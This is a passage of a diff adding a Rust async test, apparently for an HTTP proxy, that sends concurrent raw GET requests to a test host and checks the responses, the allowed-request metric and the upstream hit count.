+                    "GET http://concurrent.test:{port}/item/{i} HTTP/1.1\r\n\
+                 Host: concurrent.test:{port}\r\n\
+                 Connection: close\r\n\r\n"
+                );
+                let resp = send_raw_http_tcp(proxy_addr, &req).await;
+                assert!(resp.starts_with("HTTP/1.1 200 OK"), "req {i}: {resp}");
+                assert!(
+                    resp.contains(&format!("/item/{i}")),
+                    "req {i} response mismatched: {resp}"
+                );
+            }));
+        }
+
+        for t in tasks {
+            t.await.expect("concurrent task panicked");
+        }
+        assert_eq!(handle.metrics().http_allowed, 16);
+        assert_eq!(upstream.hit_count(), 16);
+
+        handle.shutdown().await;
+    }
+}
